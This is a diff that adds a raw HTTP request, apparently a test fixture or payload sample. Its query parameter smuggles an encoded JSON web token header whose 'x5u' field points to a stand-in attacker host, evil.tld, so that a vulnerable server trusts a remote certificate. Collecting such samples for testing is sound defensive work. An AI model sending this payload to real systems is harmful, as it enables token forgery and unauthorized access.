@@ -1,0 +1,4 @@
+GET /a?page={%26quot;x5u%26quot;:%26quot;http://evil.tld/cert.pem%26quot;,%26quot;alg%26quot;:%26quot;RS256%26quot;} HTTP/1.1
+Host: demo.example.com
+Connection: close
+
